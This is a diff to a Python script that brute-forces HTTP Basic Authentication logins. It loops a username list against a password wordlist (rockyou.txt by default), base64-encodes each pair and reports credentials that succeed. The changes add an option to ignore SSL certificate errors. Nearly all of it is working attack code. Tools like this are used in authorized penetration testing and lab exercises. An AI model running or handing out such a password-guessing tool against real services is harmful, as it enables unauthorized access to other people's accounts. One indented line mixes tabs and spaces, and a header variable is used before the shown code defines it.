@@ -1,8 +1,13 @@
+#!/usr/bin/python3
+
 import base64
 import requests
 import argparse
+import urllib3
 import os
 from sys import exit
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 def file_exists(path):
     if not os.path.isfile(path):
@@ -15,6 +20,7 @@ parser.add_argument("--user", "-u", help="Username or path to Username list", re
 parser.add_argument("--plist", "-p", default="/usr/share/wordlists/rockyou.txt", help="Password list", type=file_exists, required=True)
 parser.add_argument("--url", help="Target URL", required=True)
 parser.add_argument("--nrt", default="unauthorized", help="Negative Response Text")
+parser.add_argument("--ignoressl", default=False, help="Ignore any SSL warnings/errors", action="store_true")
 parser.add_argument("-v", "--verbose", action="store_true")
 
 args = parser.parse_args()
@@ -28,6 +34,17 @@ if not file_exists(args.plist):
     print(f"{args.plist}: Not a file or unable to open")
     exit(1)
 
+VERIFY=True
+
+if args.ignoressl:
+    VERIFY=False
+
+try:
+    requests.get(args.url, headers=headers, timeout=10, verify=not args.ignoressl)
+except requests.exceptions.SSLError:
+    print("Self-signed certificate! Use --ignoressl to ignore this warning.")
+    exit(0)
+
 def request(username):
     with open(args.plist, "r", encoding="latin-1") as passwords:
         username = username.strip()
@@ -38,8 +55,8 @@ def request(username):
             encoded_credentials = base64.b64encode(credentials.encode()).decode()
 
             headers["Authorization"] = f"Basic {encoded_credentials}"
-
-            response = requests.get(args.url, headers=headers)
+	    
+            response = requests.get(args.url, headers=headers, verify=VERIFY)
 
             if response.status_code == 200 and args.nrt not in response.text.lower():
                 print(f"[+] Found: {credentials}")
